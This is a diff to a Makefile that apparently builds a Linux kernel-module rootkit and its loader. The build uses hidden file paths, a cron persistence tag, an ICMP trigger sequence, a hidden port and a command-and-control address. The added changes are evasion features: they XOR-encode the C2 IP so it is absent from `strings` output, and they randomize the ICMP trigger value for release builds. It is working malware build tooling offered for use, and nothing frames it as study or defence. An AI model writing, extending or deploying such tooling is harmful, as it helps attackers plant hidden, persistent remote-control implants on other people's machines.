@@ -14,6 +14,18 @@ STAGER_PATH ?= /var/lib/.config_helper
 BLOB_PATH ?= /var/lib/.system_cache_data
 CRON_TAG ?= SYS_CACHE_INIT
 
+
+# F6: Auto-randomize ICMP_MAGIC_SEQ for `make release` when operator kept the
+# public dev default (1337). Runs only in the host make; kbuild sub-makes are
+# excluded by the KERNELRELEASE guard so they never shell out randomly.
+ifeq ($(KERNELRELEASE),)
+ifeq ($(MAKECMDGOALS),release)
+ifeq ($(ICMP_MAGIC_SEQ),1337)
+ICMP_MAGIC_SEQ := $(shell python3 -c "import random; print(random.randint(10000,60000))")
+$(info [release] ICMP_MAGIC_SEQ auto-randomized to $(ICMP_MAGIC_SEQ))
+endif
+endif
+endif
 # Derived
 KO = $(MODULE_NAME).ko
 RELEASE_DIR = $(NCH_DIR)/dist
@@ -94,6 +106,13 @@ NCH_UNLOCK_HASH := $(shell python3 -c \
      s='$(TRIGGER_SECRET)'.encode()[:32]; \
      print(hashlib.sha256(s+b'ul').hexdigest()[:8])" 2>/dev/null || echo "00000000")
 DEFS += -DNCH_UNLOCK_HASH='"$(NCH_UNLOCK_HASH)"'
+# F5: XOR-encode C2 IP — prevents IP from appearing in `strings dist/loader`.
+# Key derived from first byte of TRIGGER_SECRET so it varies per deploy.
+NCH_C2_XOR := $(shell python3 -c "print(ord('$(TRIGGER_SECRET)'[0]) & 0xFF)" 2>/dev/null || echo 42)
+NCH_C2_IP_ENC := $(shell python3 -c \
+    "k=$(NCH_C2_XOR); ip='$(C2_IP)'; print('{'+','.join(str(ord(c)^k) for c in ip)+',0}')" \
+    2>/dev/null || echo '{0}')
+DEFS += -DNCH_C2_XOR=$(NCH_C2_XOR) -DNCH_C2_IP_ENC='$(NCH_C2_IP_ENC)'
 KMOD_CFLAGS = -DTRIGGER_SECRET_LEN=$(TRIGGER_SECRET_LEN) -DPORT=$(C2_PORT) -DHIDDEN_PORT=$(C2_PORT) $(DEFS)
 # Probe whether struct module uses core_layout (upstream >=4.5 and Ubuntu 4.4.x backport)
 # vs the older module_core/core_size fields (vanilla 3.10, CentOS 7).
@@ -204,6 +223,7 @@ all: $(TRIGGER_HDR) $(RELEASE_DIR)/loader $(LOADER_BLOB_HDR)
 clean:
 	+$(MAKE) -C $(KDIR) M=$(NCH_DIR) clean
 	rm -rf $(RELEASE_DIR)
+	rm -f $(TRIGGER_HDR)
 
 # Cross-kernel release: build + package for a specific kernel
 # Usage: make release-kver TARGET_KVER=6.8.0-147-generic
@@ -256,7 +276,7 @@ ifeq ($(_LUTIL),)
 _LUTIL := $(shell echo "void openpty(){}"|$(CC) -shared -o /dev/null -x c - -lutil 2>/dev/null && echo "-lutil" || echo "")
 endif
 $(RELEASE_DIR)/loader: $(LOADER_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
-	gcc -std=c99 -Os $(_LOADER_STATIC) -DC2_IP='"$(C2_IP)"' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) $(_LUTIL)
+	gcc -std=c99 -Os $(_LOADER_STATIC) -DNCH_C2_XOR=$(NCH_C2_XOR) -DNCH_C2_IP_ENC='$(NCH_C2_IP_ENC)' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) $(_LUTIL)
 	strip $@
 
 # ---- Encrypted blob from .ko (key-separated: nonce+ct only) ----
